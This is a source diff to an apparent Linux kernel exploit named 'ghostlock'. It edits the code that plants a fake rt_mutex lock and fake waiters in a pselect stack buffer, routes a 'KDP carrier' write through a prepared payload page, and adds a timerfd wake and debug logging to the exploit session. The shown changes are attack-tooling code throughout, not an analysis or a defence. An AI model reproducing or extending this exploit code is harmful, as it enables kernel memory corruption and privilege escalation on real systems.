@@ -437,7 +437,11 @@ namespace ghostlock::route {
          * so the host can probe exactly what the walk used.
          * See docs/analysis/{payload-page-option2,select-noncompact-anchor}-plan.md. */
         uint64_t lock_word = session::g_exploit_session.heap.current.fake_lock;
-        if (const auto anchor_image = context->layout.lock_anchor_image) {
+        /* The KDP carrier insertion forces the prepared payload page: the
+         * write's value and parent live in that page, and the page-free path
+         * cannot carry them. The page's own fake lock is the walk's lock. */
+        if (const auto anchor_image = context->layout.lock_anchor_image;
+            anchor_image && !support::page_route_forced()) {
             /* Rotate the anchor per attempt. This lock object is NOT private
              * to us: the kernel enqueues waiters into it (rb_add_cached sets
              * lock->waiters.rb_leftmost), and those waiters live in a pselect
@@ -572,7 +576,8 @@ namespace ghostlock::route {
              * prio/deadline words are not load-bearing here: 6.6+ rewrites them
              * from the task on enqueue (waiter_update_prio()). */
             const bool anchor_present =
-                    context->layout.lock_anchor_image.has_value();
+                    context->layout.lock_anchor_image.has_value() &&
+                    !support::page_route_forced();
             const memory::WaiterTreeStamp tree_stamp =
                     anchor_present ? memory::waiter_tree_stamp(stamp_layout)
                                    : memory::WaiterTreeStamp{};
@@ -656,6 +661,9 @@ namespace ghostlock::route::select_stack {
              * spent; both make the fake waiter unsafe to walk. */
             return fail(34, ENOSPC);
         }
+        /* wake_on_pulse: let the consumer arm this timerfd after the pulse so
+         * the pselect returns at once instead of sleeping the full window. */
+        support::publish_route_wake_fd(block_fd());
         pr_info("pselect route setup shift=%d page=%016zx "
                 "fake_lock=%016zx fake_w0=%016zx fake_task=%016zx "
                 "in0=%016llx in3=%016llx out0=%016llx ex0=%016llx "
@@ -755,6 +763,11 @@ namespace ghostlock::route::select_stack {
                     exception_set.raw(), &timeout);
             }
             select_errno = errno;
+            /* Decisive split: the pselect return vs. the disarm's second PI
+             * walk that runs before "post-select" -- a route that never
+             * reaches this line is stuck inside the syscall. */
+            pr_info("pselect returned ret=%d errno=%d\n", select_result,
+                    select_errno);
             /* The consumer's call is still in the kernel and the walk reads the
              * stamped fd_set buffer out of THIS thread's stack. Everything below
              * writes over that stack, so close the sequence and wait it out. */
